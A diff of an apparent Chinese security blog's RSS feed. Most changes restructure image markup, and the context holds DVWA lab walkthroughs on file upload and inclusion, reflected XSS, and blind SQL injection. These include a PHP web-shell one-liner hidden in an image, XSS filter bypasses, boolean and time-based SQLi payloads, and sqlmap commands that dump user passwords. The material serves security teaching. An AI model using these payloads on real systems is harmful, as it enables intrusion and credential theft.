-    <a data-fancybox="gallery" href="/images/blog/blog-5979e1768347.webp">
-        <img src="/images/blog/blog-5979e1768347.webp"
-             alt="010 Editor 里 muma.png 末尾追加 &lt;?php @eval($_POST［&#39;123&#39;］);?&gt;（红框）"
-             
-             loading="lazy" decoding="async" width="1600" height="483"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-5979e1768347.webp">
+    <img src="/images/blog/blog-5979e1768347.webp"
+         alt="010 Editor 里 muma.png 末尾追加 &lt;?php @eval($_POST［&#39;123&#39;］);?&gt;（红框）"
+         
+         loading="lazy" decoding="async" width="1600" height="483"/>
+</a>
 </p>
 <p>文件上传成功</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/blog/blog-8c31a615c4ff.webp">
-        <img src="/images/blog/blog-8c31a615c4ff.webp"
-             alt="上传 1.png 成功，提示 ../../hackable/uploads/1.png successfully uploaded!"
-             
-             loading="lazy" decoding="async" width="499" height="205"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-8c31a615c4ff.webp">
+    <img src="/images/blog/blog-8c31a615c4ff.webp"
+         alt="上传 1.png 成功，提示 ../../hackable/uploads/1.png successfully uploaded!"
+         
+         loading="lazy" decoding="async" width="499" height="205"/>
+</a>
 </p>
 <p>2、但此时2.jpg是个图像文件，无法使用蚁剑连接。我们需要将2.jpg作为php文件执行，使用文件包含漏洞( File Inclusion)，构造payload。</p>
 <div class="highlight"><div class="chroma">
@@ -2907,14 +2765,12 @@
 <pre tabindex="0" class="chroma"><code class="language-gdscript3" data-lang="gdscript3"><span class="line"><span class="cl"><span class="n">http</span><span class="p">:</span><span class="o">//</span><span class="n">dvwa</span><span class="o">/</span><span class="n">vulnerabilities</span><span class="o">/</span><span class="n">fi</span><span class="o">/</span><span class="err">?</span><span class="n">page</span><span class="o">=</span><span class="n">file</span><span class="p">:</span><span class="o">///</span><span class="n">D</span><span class="p">:</span>\<span class="n">phpstudy_pro</span>\<span class="n">WWW</span>\<span class="n">DVWA</span><span class="o">-</span><span class="n">master</span>\<span class="n">hackable</span>\<span class="n">uploads</span>\<span class="mf">1.</span><span class="n">png</span>
 </span></span></code></pre></td></tr></table>
 </div>
-</div><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/blog/blog-27927080bb06.webp">
-        <img src="/images/blog/blog-27927080bb06.webp"
-             alt="用 file:/// 包含上传的 1.png，页面输出一堆乱码，说明 PHP 被当文本读取"
-             
-             loading="lazy" decoding="async" width="1600" height="490"/>
-    </a>
-</div>
+</div><p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-27927080bb06.webp">
+    <img src="/images/blog/blog-27927080bb06.webp"
+         alt="用 file:/// 包含上传的 1.png，页面输出一堆乱码，说明 PHP 被当文本读取"
+         
+         loading="lazy" decoding="async" width="1600" height="490"/>
+</a>
 </p>
 <h2 id="impossible">Impossible</h2><div class="highlight"><div class="chroma">
 <table class="lntable"><tr><td class="lntd">
@@ -3054,14 +2910,12 @@
       <pubDate>Tue, 24 Sep 2024 12:22:37 +0000</pubDate>
       <guid>https://yuexuan521.github.io/zh/posts/%E7%BD%91%E7%BB%9C%E5%AE%89%E5%85%A8-dvwa%E9%80%9A%E5%85%B3%E6%8C%87%E5%8D%97-dvwa-reflected-cross-site-scripting-%E5%8F%8D%E5%B0%84%E5%9E%8B-xss/</guid>
       <description>DVWA Reflected Cross Site Scripting (反射型 XSS) 的通关记录，包含漏洞原理、利用步骤、Payload 说明与防御要点。</description>
-      <content:encoded><![CDATA[<h2 id="dvwareflected-cross-site-scripting-反射型-xss">DVWAReflected Cross Site Scripting (反射型 XSS)</h2><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/blog/blog-232c9d97d5fd.webp">
-        <img src="/images/blog/blog-232c9d97d5fd.webp"
-             alt="DVWA 标志（文章封面）"
-             
-             loading="eager" decoding="async" fetchpriority="high" width="1600" height="1019"/>
-    </a>
-</div>
+      <content:encoded><![CDATA[<h2 id="dvwareflected-cross-site-scripting-反射型-xss">DVWAReflected Cross Site Scripting (反射型 XSS)</h2><p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-232c9d97d5fd.webp">
+    <img src="/images/blog/blog-232c9d97d5fd.webp"
+         alt="DVWA 标志（文章封面）"
+         
+         loading="eager" decoding="async" fetchpriority="high" width="1600" height="1019"/>
+</a>
 </p>
 <hr>
 <p>参考文献</p>
@@ -3128,23 +2982,19 @@
 </span></span><span class="line"><span class="cl">alert() 是JavaScript的一个内置函数，用于显示带有一条消息的对话框。用户必须点击确定按钮才能关闭这个对话框并继续操作页面。
 </span></span></code></pre></td></tr></table>
 </div>
-</div><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/blog/blog-7effc3b5acf8.webp">
-        <img src="/images/blog/blog-7effc3b5acf8.webp"
-             alt="XSS Reflected 页面，输入框里填了 "
-             
-             loading="lazy" decoding="async" width="1585" height="565"/>
-    </a>
-</div>
+</div><p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-7effc3b5acf8.webp">
+    <img src="/images/blog/blog-7effc3b5acf8.webp"
+         alt="XSS Reflected 页面，输入框里填了 "
+         
+         loading="lazy" decoding="async" width="1585" height="565"/>
+</a>
 </p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/blog/blog-bac629beeb73.webp">
-        <img src="/images/blog/blog-bac629beeb73.webp"
-             alt="提交后地址栏带上 payload，页面弹出对话框显示 /XSS/"
-             
-             loading="lazy" decoding="async" width="1360" height="256"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-bac629beeb73.webp">
+    <img src="/images/blog/blog-bac629beeb73.webp"
+         alt="提交后地址栏带上 payload，页面弹出对话框显示 /XSS/"
+         
+         loading="lazy" decoding="async" width="1360" height="256"/>
+</a>
 </p>
 <p>3、 <strong>解决方案</strong> :</p>
 <ul>
@@ -3221,23 +3071,19 @@
 </span></span><span class="line"><span class="cl">//绕过&lt;script&gt;
 </span></span></code></pre></td></tr></table>
 </div>
-</div><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/blog/blog-d118284b24a7.webp">
-        <img src="/images/blog/blog-d118284b24a7.webp"
-             alt="输入改成 &lt;scr"
-             
-             loading="lazy" decoding="async" width="1588" height="607"/>
-    </a>
-</div>
+</div><p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-d118284b24a7.webp">
+    <img src="/images/blog/blog-d118284b24a7.webp"
+         alt="输入改成 &lt;scr"
+         
+         loading="lazy" decoding="async" width="1588" height="607"/>
+</a>
 </p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/blog/blog-d56dbd9b80da.webp">
-        <img src="/images/blog/blog-d56dbd9b80da.webp"
-             alt="这种嵌套写法仍然弹出 /XSS/，说明过滤被绕过"
-             
-             loading="lazy" decoding="async" width="1377" height="265"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-d56dbd9b80da.webp">
+    <img src="/images/blog/blog-d56dbd9b80da.webp"
+         alt="这种嵌套写法仍然弹出 /XSS/，说明过滤被绕过"
+         
+         loading="lazy" decoding="async" width="1377" height="265"/>
+</a>
 </p>
 <h3 id="high">High</h3><p>1、分析网页源代码</p>
 <div class="highlight"><div class="chroma">
@@ -3343,14 +3189,12 @@
 </span></span><span class="line"><span class="cl"><span class="err">攻击原理：当这段</span><span class="n">SVG代码被嵌入到一个网页中</span><span class="err">，一旦</span><span class="n">SVG图形加载完成</span><span class="err">，</span><span class="n">onload事件就会触发</span><span class="err">，并执行</span><span class="n">alert</span><span class="p">(</span><span class="o">/</span><span class="n">xss</span><span class="o">/</span><span class="p">),</span> <span class="err">弹出一个包含</span><span class="o">/</span><span class="n">xss</span><span class="o">/</span><span class="err">的警告框。实质上，这揭示了网页对用户输入数据处理不当，允许执行恶意脚本的风险。攻击者可以利用这一点，不仅限于弹窗，还可以执行任何</span><span class="n">JavaScript代码</span><span class="err">，实现更深层次的攻击，如窃取用户数据、操控页面内容、发起进一步的攻击等。</span>
 </span></span></code></pre></td></tr></table>
 </div>
-</div><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/blog/blog-09da43cfb8d1.webp">
-        <img src="/images/blog/blog-09da43cfb8d1.webp"
-             alt="换成  同样触发弹窗，页面回显 Hello"
-             
-             loading="lazy" decoding="async" width="1600" height="405"/>
-    </a>
-</div>
+</div><p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-09da43cfb8d1.webp">
+    <img src="/images/blog/blog-09da43cfb8d1.webp"
+         alt="换成  同样触发弹窗，页面回显 Hello"
+         
+         loading="lazy" decoding="async" width="1600" height="405"/>
+</a>
 </p>
 <h3 id="impossible">Impossible</h3><div class="highlight"><div class="chroma">
 <table class="lntable"><tr><td class="lntd">
@@ -3402,14 +3246,12 @@
       <pubDate>Mon, 23 Sep 2024 12:22:12 +0000</pubDate>
       <guid>https://yuexuan521.github.io/zh/posts/%E7%BD%91%E7%BB%9C%E5%AE%89%E5%85%A8-dvwa%E9%80%9A%E5%85%B3%E6%8C%87%E5%8D%97-dvwa-sql-injection-blind-sql%E7%9B%B2%E6%B3%A8/</guid>
       <description>DVWA SQL Injection (Blind SQL盲注) 的通关记录，包含漏洞原理、利用步骤、Payload 说明与防御要点。</description>
-      <content:encoded><![CDATA[<h2 id="dvwasqlinjection-blind">DVWASQLInjection (Blind)</h2><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/blog/blog-232c9d97d5fd.webp">
-        <img src="/images/blog/blog-232c9d97d5fd.webp"
-             alt="DVWA 标志（文章封面）"
-             
-             loading="eager" decoding="async" fetchpriority="high" width="1600" height="1019"/>
-    </a>
-</div>
+      <content:encoded><![CDATA[<h2 id="dvwasqlinjection-blind">DVWASQLInjection (Blind)</h2><p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-232c9d97d5fd.webp">
+    <img src="/images/blog/blog-232c9d97d5fd.webp"
+         alt="DVWA 标志（文章封面）"
+         
+         loading="eager" decoding="async" fetchpriority="high" width="1600" height="1019"/>
+</a>
 </p>
 <hr>
 <p>参考文献</p>
@@ -3565,14 +3407,12 @@
 </span></span></span></code></pre></td></tr></table>
 </div>
 </div><p>网页不会直接返回数据，而是返回特定信息。比如输入1，页面返回“User ID exists in the database.”，查询内容没有回显。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/blog/blog-530293b5dccc.webp">
-        <img src="/images/blog/blog-530293b5dccc.webp"
-             alt="SQL Injection (Blind) 页面，输入 1 后提示 User ID exists in the database."
-             
-             loading="lazy" decoding="async" width="1344" height="772"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-530293b5dccc.webp">
+    <img src="/images/blog/blog-530293b5dccc.webp"
+         alt="SQL Injection (Blind) 页面，输入 1 后提示 User ID exists in the database."
+         
+         loading="lazy" decoding="async" width="1344" height="772"/>
+</a>
 </p>
 <h3 id="布尔盲注">布尔盲注</h3><blockquote>
 <p><strong>布尔盲注</strong> ：通过构造SQL查询使结果影响网页响应（如页面内容变化），从而通过真/假判断逐位推测数据库信息。</p>
@@ -3587,14 +3427,12 @@
 <pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">1&#39; and 1=1#
 </span></span></code></pre></td></tr></table>
 </div>
-</div><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/blog/blog-b08683ff597a.webp">
-        <img src="/images/blog/blog-b08683ff597a.webp"
-             alt="输入 1&rsquo; and 1=1# 仍提示 exists，说明单引号注入成立"
-             
-             loading="lazy" decoding="async" width="1351" height="766"/>
-    </a>
-</div>
+</div><p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-b08683ff597a.webp">
+    <img src="/images/blog/blog-b08683ff597a.webp"
+         alt="输入 1&rsquo; and 1=1# 仍提示 exists，说明单引号注入成立"
+         
+         loading="lazy" decoding="async" width="1351" height="766"/>
+</a>
 </p>
 <p>注入以下语句，根据回显信息查询失败。由此，判断此为字符型注入，并且需要单引号闭合。</p>
 <div class="highlight"><div class="chroma">
@@ -3605,14 +3443,12 @@
 <pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">1&#39; and 1=2#
 </span></span></code></pre></td></tr></table>
 </div>
-</div><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/blog/blog-e7ab516f5d95.webp">
-        <img src="/images/blog/blog-e7ab516f5d95.webp"
-             alt="输入 1&rsquo; and 1=2# 提示 MISSING，布尔真假可由回显区分"
-             
-             loading="lazy" decoding="async" width="1342" height="766"/>
-    </a>
-</div>
+</div><p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-e7ab516f5d95.webp">
+    <img src="/images/blog/blog-e7ab516f5d95.webp"
+         alt="输入 1&rsquo; and 1=2# 提示 MISSING，布尔真假可由回显区分"
+         
+         loading="lazy" decoding="async" width="1342" height="766"/>
+</a>
 </p>
 <p>2、获取版本号</p>
 <p>首先探测版本号的长度，使用substr函数提取返回的版本号字符串，用length函数获得版本号字符串的长度，判断与猜测长度&quot;1&quot;是否相等。返回查询不存在，说明版本号字符串长度不为猜测长度&quot;1&quot;。</p>
@@ -3632,14 +3468,12 @@
 </span></span><span class="line"><span class="cl">// substr( string, start, length) 函数用于截取字符串 string，start 为起始位置，length 为长度。
 </span></span></code></pre></td></tr></table>
 </div>
-</div><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/blog/blog-3286a25f275e.webp">
-        <img src="/images/blog/blog-3286a25f275e.webp"
-             alt="用 length(substr((select …))) 构造 payload，页面提示 MISSING"
-             
-             loading="lazy" decoding="async" width="783" height="225"/>
-    </a>
-</div>
+</div><p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-3286a25f275e.webp">
+    <img src="/images/blog/blog-3286a25f275e.webp"
+         alt="用 length(substr((select …))) 构造 payload，页面提示 MISSING"
+         
+         loading="lazy" decoding="async" width="783" height="225"/>
+</a>
 </p>
 <p>迭代查询语句，最后在猜测长度&quot;6&quot;返回查询存在，说明版本号字符串长度为6</p>
 <div class="highlight"><div class="chroma">
@@ -3650,14 +3484,12 @@
 <pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">1&#39; and length(substr((select version()),1)) = 6 #
 </span></span></code></pre></td></tr></table>
 </div>
-</div><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/blog/blog-045f9fb39ce5.webp">
-        <img src="/images/blog/blog-045f9fb39ce5.webp"
-             alt="同一条 payload 换条件后提示 exists，可据此逐位推断"
-             
-             loading="lazy" decoding="async" width="814" height="226"/>
-    </a>
-</div>
+</div><p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-045f9fb39ce5.webp">
+    <img src="/images/blog/blog-045f9fb39ce5.webp"
+         alt="同一条 payload 换条件后提示 exists，可据此逐位推断"
+         
+         loading="lazy" decoding="async" width="814" height="226"/>
+</a>
 </p>
 <p>接下来获取版本号字符串的内容，MySql的版本号由三个数字部分和可选的后缀组成，用点(“.”)分隔各个部分，形如 <code>5.7.23</code> 。猜测第一个数字为’5’，注入以下语句，返回查询结果存在，说明第一个字符为’5’。</p>
 <div class="highlight"><div class="chroma">
@@ -3668,14 +3500,12 @@
 <pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">1&#39; and substr((select version()),1,1) = &#39;5&#39;#
 </span></span></code></pre></td></tr></table>
 </div>
-</div><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/blog/blog-5cf57cff0b98.webp">
-        <img src="/images/blog/blog-5cf57cff0b98.webp"
-             alt="用 substr((select …)) 猜字符，回显 exists"
-             
-             loading="lazy" decoding="async" width="727" height="232"/>
-    </a>
-</div>
+</div><p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-5cf57cff0b98.webp">
+    <img src="/images/blog/blog-5cf57cff0b98.webp"
+         alt="用 substr((select …)) 猜字符，回显 exists"
+         
+         loading="lazy" decoding="async" width="727" height="232"/>
+</a>
 </p>
 <p>通过采用穷举的方法，逐步尝试输入0 ~ 9的数字以及&quot;.&ldquo;符号，来进行SQL盲注攻击。在这一过程中，每一次注入测试都是为了识别能够成功执行的SQL查询部分。最终，将得到的字符片段拼接起来，确定了MySQL数据库的版本号为“5.7.26”。</p>
 <div class="highlight"><div class="chroma">
@@ -3709,14 +3539,12 @@
 </span></span><span class="line"><span class="cl">// SLEEP()函数是一个用于控制程序流程的函数，它能够让当前的SQL语句执行暂停一定的时间后再继续。
 </span></span></code></pre></td></tr></table>
 </div>
-</div><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/blog/blog-a1859608508b.webp">
-        <img src="/images/blog/blog-a1859608508b.webp"
-             alt="Burp 抓到 id=1&rsquo; and sleep(3)#，响应 32 millis，没有产生延时"
-             
-             loading="lazy" decoding="async" width="1600" height="836"/>
-    </a>
-</div>
+</div><p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-a1859608508b.webp">
+    <img src="/images/blog/blog-a1859608508b.webp"
+         alt="Burp 抓到 id=1&rsquo; and sleep(3)#，响应 32 millis，没有产生延时"
+         
+         loading="lazy" decoding="async" width="1600" height="836"/>
+</a>
 </p>
 <p>注入以下语句，服务器响应时间达到3秒，说明sleep()函数执行，判断注入类型为字符型盲注。</p>
 <div class="highlight"><div class="chroma">
@@ -3727,14 +3555,12 @@
 <pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">1&#39; and sleep(3) #
 </span></span></code></pre></td></tr></table>
 </div>
-</div><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/blog/blog-53eafe6b9138.webp">
-        <img src="/images/blog/blog-53eafe6b9138.webp"
-             alt="去掉引号改成 id=1 and sleep(3)#，响应 3053 millis，时间盲注成立"
-             
-             loading="lazy" decoding="async" width="1600" height="828"/>
-    </a>
-</div>
+</div><p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-53eafe6b9138.webp">
+    <img src="/images/blog/blog-53eafe6b9138.webp"
+         alt="去掉引号改成 id=1 and sleep(3)#，响应 3053 millis，时间盲注成立"
+         
+         loading="lazy" decoding="async" width="1600" height="828"/>
+</a>
 </p>
 <p>2、获取版本号</p>
 <p>注入以下语句，猜测版本号字符串的长度为1，服务器响应很快，说明sleep()函数没有执行。</p>
@@ -3757,14 +3583,12 @@
 <pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">1&#39; and if(length(substr((select version()), 1)) = 6, sleep(3), 1)#
 </span></span></code></pre></td></tr></table>
 </div>
-</div><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/blog/blog-2da673fb0618.webp">
-        <img src="/images/blog/blog-2da673fb0618.webp"
-             alt="id=1&rsquo; and if(…,sleep(3),1)# 同样延时到 3036 millis"
-             
-             loading="lazy" decoding="async" width="1600" height="825"/>
-    </a>
-</div>
+</div><p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-2da673fb0618.webp">
+    <img src="/images/blog/blog-2da673fb0618.webp"
+         alt="id=1&rsquo; and if(…,sleep(3),1)# 同样延时到 3036 millis"
+         
+         loading="lazy" decoding="async" width="1600" height="825"/>
+</a>
 </p>
 <p>接下来获取版本号字符串的内容，MySql 的版本号由三个数字部分和可选的后缀组成，用点(“.”)分隔各个部分，形如 <code>5.7.23</code> 。猜测第一个数字为’5’，注入以下语句，服务器响应时间大于三秒，说明第一个字符为’5’。</p>
 <div class="highlight"><div class="chroma">
@@ -3802,14 +3626,12 @@
 <pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">sqlmap -u &#34;http://dvwa/vulnerabilities/sqli_blind/?id=1&amp;Submit=Submit#&#34; --cookie &#34;PHPSESSID=psuncupdhgq2rj4lkp7jp1s1h3; security=low&#34; --batch --dbs
 </span></span></code></pre></td></tr></table>
 </div>
-</div><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/blog/blog-85468e92f553.webp">
-        <img src="/images/blog/blog-85468e92f553.webp"
-             alt="sqlmap 识别后端为 MySQL &gt;= 5.0，并列出 5 个数据库"
-             
-             loading="lazy" decoding="async" width="780" height="457"/>
-    </a>
-</div>
+</div><p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-85468e92f553.webp">
+    <img src="/images/blog/blog-85468e92f553.webp"
+         alt="sqlmap 识别后端为 MySQL &gt;= 5.0，并列出 5 个数据库"
+         
+         loading="lazy" decoding="async" width="780" height="457"/>
+</a>
 </p>
 <p>得到数据库名后，选择dvwa数据库，爆破dvwa数据库下的表名。</p>
 <div class="highlight"><div class="chroma">
@@ -3820,14 +3642,12 @@
 <pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">sqlmap -u &#34;http://dvwa/vulnerabilities/sqli_blind/?id=1&amp;Submit=Submit#&#34; --cookie &#34;PHPSESSID=psuncupdhgq2rj4lkp7jp1s1h3; security=low&#34; --batch -D dvwa --tables
 </span></span></code></pre></td></tr></table>
 </div>
-</div><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/blog/blog-1fbfca21fc11.webp">
-        <img src="/images/blog/blog-1fbfca21fc11.webp"
-             alt="sqlmap 列出 dvwa 库的 guestbook 与 users 两张表"
-             
-             loading="lazy" decoding="async" width="772" height="372"/>
-    </a>
-</div>
+</div><p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-1fbfca21fc11.webp">
+    <img src="/images/blog/blog-1fbfca21fc11.webp"
+         alt="sqlmap 列出 dvwa 库的 guestbook 与 users 两张表"
+         
+         loading="lazy" decoding="async" width="772" height="372"/>
+</a>
 </p>
 <p>选择users数据表，查看users数据表有哪些字段</p>
 <div class="highlight"><div class="chroma">
@@ -3838,14 +3658,12 @@
 <pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">sqlmap -u &#34;http://dvwa/vulnerabilities/sqli_blind/?id=1&amp;Submit=Submit#&#34; --cookie &#34;PHPSESSID=psuncupdhgq2rj4lkp7jp1s1h3; security=low&#34; --batch -D dvwa -T users --columns
 </span></span></code></pre></td></tr></table>
 </div>
-</div><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/blog/blog-73b25a150f6b.webp">
-        <img src="/images/blog/blog-73b25a150f6b.webp"
-             alt="sqlmap 列出 users 表的 8 个字段及类型"
-             
-             loading="lazy" decoding="async" width="553" height="436"/>
-    </a>
-</div>
+</div><p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-73b25a150f6b.webp">
+    <img src="/images/blog/blog-73b25a150f6b.webp"
+         alt="sqlmap 列出 users 表的 8 个字段及类型"
+         
+         loading="lazy" decoding="async" width="553" height="436"/>
+</a>
 </p>
 <p>选择users数据表下的user、password字段</p>
 <div class="highlight"><div class="chroma">
@@ -3856,14 +3674,12 @@
 <pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">sqlmap -u &#34;http://dvwa/vulnerabilities/sqli_blind/?id=1&amp;Submit=Submit#&#34; --cookie &#34;PHPSESSID=psuncupdhgq2rj4lkp7jp1s1h3; security=low&#34; --batch -D dvwa -T users -C user,password --dump
 </span></span></code></pre></td></tr></table>
 </div>
-</div><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/blog/blog-e9857af4807b.webp">
-        <img src="/images/blog/blog-e9857af4807b.webp"
-             alt="sqlmap dump 出 5 条账号密码，并附上解出的明文"
-             
-             loading="lazy" decoding="async" width="913" height="349"/>
-    </a>
-</div>
+</div><p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-e9857af4807b.webp">
+    <img src="/images/blog/blog-e9857af4807b.webp"
+         alt="sqlmap dump 出 5 条账号密码，并附上解出的明文"
+         
+         loading="lazy" decoding="async" width="913" height="349"/>
+</a>
 </p>
 <h2 id="medium">Medium</h2><p>0、分析网页源代码</p>
 <div class="highlight"><div class="chroma">
@@ -3929,23 +3745,19 @@
 </span></span></span></code></pre></td></tr></table>
 </div>
 </div><p>将DVWA Security调整到Medium级别，发现原本提交数据的文本框变成了下拉列表，需要使用Burp Suite抓包修改提交数据。同时，源代码中使用mysqli_real_escape_string()函数防范SQL注入，mysqli_real_escape_string()函数会转义字符串中的特殊字符，如 \x00、\n、\r、\、&rsquo;、&rdquo; 和 \x1a。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/blog/blog-cf371ef9c1ee.webp">
-        <img src="/images/blog/blog-cf371ef9c1ee.webp"
-             alt="medium 级别下输入框变成下拉框，选中 1"
-             
-             loading="lazy" decoding="async" width="745" height="217"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-cf371ef9c1ee.webp">
+    <img src="/images/blog/blog-cf371ef9c1ee.webp"
+         alt="medium 级别下输入框变成下拉框，选中 1"
+         
+         loading="lazy" decoding="async" width="745" height="217"/>
+</a>
 </p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/blog/blog-199aef19ebb1.webp">
-        <img src="/images/blog/blog-199aef19ebb1.webp"
-             alt="Burp 拦截 POST sql_blind/，请求体为 id=1&amp;Submit=Submit，security=medium"
-             
-             loading="lazy" decoding="async" width="1453" height="586"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-199aef19ebb1.webp">
+    <img src="/images/blog/blog-199aef19ebb1.webp"
+         alt="Burp 拦截 POST sql_blind/，请求体为 id=1&amp;Submit=Submit，security=medium"
+         
+         loading="lazy" decoding="async" width="1453" height="586"/>
+</a>
 </p>
 <p>虽然单引号在Medium级别中被转义，但我们可以使用ASCII码值来代替原来单引号括起来的字符。ascii() 函数可以将字符转换成 ASCII码值，然后我们同样把版本号的各个字符提取出来，然后和 0 ~ 9 和 “.” 11 个字符的 ASCII码值作比较。例如注入如下内容，可以测试出版本号第一个字符为 “5”。</p>
 <div class="highlight"><div class="chroma">
@@ -3956,14 +3768,12 @@
 <pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">1 and ascii(substr((select version()), 1, 1)) = 53#
 </span></span></code></pre></td></tr></table>
 </div>
-</div><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/blog/blog-1487bbf1e00c.webp">
-        <img src="/images/blog/blog-1487bbf1e00c.webp"
-             alt="改包为 id=1&rsquo; and ascii(substr((select version()),1,1)) = 53#，响应提示 exists（红框）"
-             
-             loading="lazy" decoding="async" width="1600" height="440"/>
-    </a>
-</div>
+</div><p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-1487bbf1e00c.webp">
+    <img src="/images/blog/blog-1487bbf1e00c.webp"
+         alt="改包为 id=1&rsquo; and ascii(substr((select version()),1,1)) = 53#，响应提示 exists（红框）"
+         
+         loading="lazy" decoding="async" width="1600" height="440"/>
+</a>
 </p>
 <div class="highlight"><div class="chroma">
 <table class="lntable"><tr><td class="lntd">
@@ -4004,14 +3814,12 @@
 <pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">1 and if(ascii(substr((select version()), 1, 1)) = 53, sleep(3), 1)#
 </span></span></code></pre></td></tr></table>
 </div>
-</div><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/blog/blog-0ddd069fb575.webp">
-        <img src="/images/blog/blog-0ddd069fb575.webp"
-             alt="改用 if(ascii(&hellip;)=53, sleep(3), 1) 判断，响应 3043 millis"
-             
-             loading="lazy" decoding="async" width="1600" height="830"/>
-    </a>
-</div>
+</div><p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-0ddd069fb575.webp">
+    <img src="/images/blog/blog-0ddd069fb575.webp"
+         alt="改用 if(ascii(&hellip;)=53, sleep(3), 1) 判断，响应 3043 millis"
+         
+         loading="lazy" decoding="async" width="1600" height="830"/>
+</a>
 </p>
 <p><strong>布尔盲注代码</strong></p>
 <div class="highlight"><div class="chroma">
@@ -4180,14 +3988,12 @@
 </span></span><span class="line"><span class="cl">sqlmap -r &#34;C:\1.txt&#34; --second-url &#34;http://dvwa/vulnerabilities/sqli_blind/&#34; --batch
 </span></span></code></pre></td></tr></table>
 </div>
-</div><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/blog/blog-68a3d5b127ac.webp">
-        <img src="/images/blog/blog-68a3d5b127ac.webp"
-             alt="sqlmap 运行中提示 HTTP error 404 (Not Found) 185 次"
-             
-             loading="lazy" decoding="async" width="952" height="166"/>
-    </a>
-</div>
+</div><p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-68a3d5b127ac.webp">
+    <img src="/images/blog/blog-68a3d5b127ac.webp"
+         alt="sqlmap 运行中提示 HTTP error 404 (Not Found) 185 次"
+         
+         loading="lazy" decoding="async" width="952" height="166"/>
+</a>
 </p>
 <p>盲注有点慢，反而对猜测的过程有更直观的认识了。</p>
 <div class="highlight"><div class="chroma">
@@ -4198,14 +4004,12 @@
 <pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">sqlmap -r &#34;C:\Users\yuexuan\Desktop\1.txt&#34; --second-url &#34;http://dvwa/vulnerabilities/sqli_blind/&#34; --batch --dbs
 </span></span></code></pre></td></tr></table>
 </div>
-</div><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/blog/blog-e11d59fdcd66.webp">
-        <img src="/images/blog/blog-e11d59fdcd66.webp"
-             alt="sqlmap 列出 5 个可用数据库"
-             
